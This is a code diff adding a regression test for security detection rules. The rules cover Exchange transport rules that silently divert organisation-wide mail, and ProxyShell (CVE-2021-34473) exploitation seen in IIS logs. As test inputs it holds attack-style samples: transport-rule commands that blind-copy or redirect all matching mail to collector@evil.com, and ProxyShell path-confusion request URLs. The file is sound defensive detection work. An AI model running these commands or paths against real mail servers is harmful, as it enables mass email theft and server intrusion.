@@ -21233,6 +21233,97 @@ function goCaseWords(src: string, probe: string): string[] {
   }
 }
 
+
+// ── 891. The org-wide mechanism, read with the mailbox's parameter names ───
+//
+// Two BEC rules claimed `New-TransportRule` and then tested it against INBOX
+// rule parameters — ForwardTo, ForwardAsAttachmentTo, RedirectTo. A transport
+// rule takes none of those. Exchange diverts mail at the organisation level
+// with `BlindCopyTo` (a silent BCC of every matching message),
+// `RedirectMessageTo`, `AddToRecipients` and `CopyTo`, and `RedirectTo` is not
+// a substring of `RedirectMessageTo` — so even the parameter that looked
+// closest matched nothing. `Set-TransportRule`, which repoints an EXISTING rule
+// and leaves nothing new to notice, appeared nowhere in the library.
+//
+// An inbox rule diverts one mailbox. A transport rule diverts everybody's mail,
+// silently, with nothing appearing in any user's Outlook.
+//
+// It went in as its own rule rather than another branch, and that was forced:
+// adding the parameters to `Business Email Compromise Setup` took its pattern
+// to 566 characters against a 500 cap, which drops the condition at runtime and
+// disables the whole rule. That rule already stands at 491.
+{
+  const compile891 = (file: string, name: string) => {
+    const src = read(file).replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+    const at = src.indexOf(`name: "${name}"`);
+    ok(at >= 0, `891: the rule "${name}" is in the library`);
+    const blk = src.slice(at, src.indexOf("ruleLogic", at));
+    const pos: RegExp[] = [], neg: RegExp[] = [];
+    for (const m of blk.matchAll(/operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+      const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+      ok(cleaned.length <= 500, `891: "${name}" stays inside the 500-char shape cap  [${cleaned.length}]`);
+      (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
+    }
+    return (line: string) => pos.every((r) => r.test(line)) && !neg.some((r) => r.test(line));
+  };
+  const firesTr = compile891("server/rules/pack02-cloud-security-rules.ts",
+    "Exchange Transport Rule Diverting Organisation Mail");
+  const firesPs = compile891("server/rules/pack07-mobile-security-advanced.ts",
+    "ProxyShell Exchange Server Exploitation (CVE-2021-34473)");
+
+  for (const [line, want, why] of [
+    ["New-TransportRule by a@corp.com Name=Journal BlindCopyTo=collector@evil.com", true,
+      "a silent BCC of every message the rule matches — the worst of the parameters, and unread"],
+    ["Set-TransportRule by a@corp.com Identity=Journal RedirectMessageTo=collector@evil.com", true,
+      "an EXISTING rule repointed, which leaves no new rule to notice"],
+    ["New-TransportRule by a@corp.com Name=X AddToRecipients=collector@evil.com", true, "a silent extra recipient"],
+    ["Remove-TransportRule by admin@corp.com Identity=Journal", false, "the diversion rule being removed"],
+    ["New-TransportRule by admin@corp.com Name=Disclaimer ApplyHtmlDisclaimerText=Confidential", false,
+      "a disclaimer rule — what transport rules are mostly for, and no diversion parameter"],
+    ["New-InboxRule by a@corp.com ForwardTo=collector@evil.com", false,
+      "an INBOX rule, which the two BEC rules already own — this one is about the org-wide mechanism"],
+
+    // The line the negation ACTUALLY guards, and the fourth time this session a
+    // negation assertion has failed to discriminate. `Remove-TransportRule` is
+    // rejected by the FIRST condition, so deleting the negation left the gate
+    // green; the case that reaches it is clearing the diversion in place, which
+    // satisfies both conditions and is somebody undoing the attack.
+    ["Set-TransportRule by admin@corp.com Identity=Journal BlindCopyTo=$null", false,
+      "the diversion being CLEARED in place — remediation, and it names the parameter it is clearing"],
+    ["Set-TransportRule by admin@corp.com Identity=Journal RedirectMessageTo=$null", false,
+      "…and the same for a redirect"],
+  ] as Array<[string, boolean, string]>) {
+    ok(firesTr(line) === want, `891: the transport-rule rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // The cap is why this is a separate rule, asserted rather than remembered.
+  const bec = read("server/rules/pack10-industry-vertical-manufacturing.ts")
+    .replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+  const bAt = bec.indexOf('name: "Business Email Compromise Setup"');
+  const bm = /operator: "regex", value: "((?:[^"\\]|\\.)*)"/.exec(bec.slice(bAt, bec.indexOf("ruleLogic", bAt)));
+  const bLen = (JSON.parse('"' + (bm?.[1] ?? "") + '"') as string).replace(/^\(\?[imsx]+\)/i, "").length;
+  ok(bLen > 450 && bLen <= 500,
+    `891: …and Business Email Compromise Setup sits at ${bLen} of 500, which is why the parameters went into a rule of their own`);
+
+  // ── ProxyShell: every branch used to require the LOG to name the exploit or
+  // the CVE. An IIS record of the attack names a URL and nothing else.
+  const iis = (path: string, ua = "Mozilla/5.0", user = "-") =>
+    `2026-09-22 09:20:05 10.0.0.5 POST ${path} 443 ${user} 203.0.113.9 ${ua} 200`;
+  for (const [line, want, why] of [
+    [iis("/autodiscover/autodiscover.json?@evil.com/powershell/?&Email=x"), true,
+      "the autodiscover path routed to the PowerShell backend — the path confusion itself"],
+    [iis("/autodiscover/autodiscover.json &Email=autodiscover/autodiscover.json%3F@evil.com"), true,
+      "the confusion payload carried in the Email parameter"],
+    [iis("/autodiscover/autodiscover.json?x=1&X-Rps-CAT=AAAA"), true, "Exchange's own PowerShell auth token in the query"],
+    [iis("/autodiscover/autodiscover.json?Email=jdoe@corp.com&Protocol=ActiveSync", "Outlook/16.0", "CORP\\jdoe"), false,
+      "Outlook's own autodiscover request — it carries an `@` on every mailbox every day, which is why a bare `@` is not a branch"],
+    [iis("/autodiscover/autodiscover.xml", "Microsoft-Outlook", "CORP\\bsmith"), false, "the older autodiscover endpoint"],
+    [iis("/owa/auth/logon.aspx?url=https://exch/owa/", "Outlook/16.0", "CORP\\jdoe"), false, "an ordinary OWA logon"],
+  ] as Array<[string, boolean, string]>) {
+    ok(firesPs(line) === want, `891: the ProxyShell rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+}
+
 console.log("\n═══════════════════════════════════════════════════");
 console.log(`  Security regression gate: ${passed} passed, ${failed} failed`);
 console.log("═══════════════════════════════════════════════════");
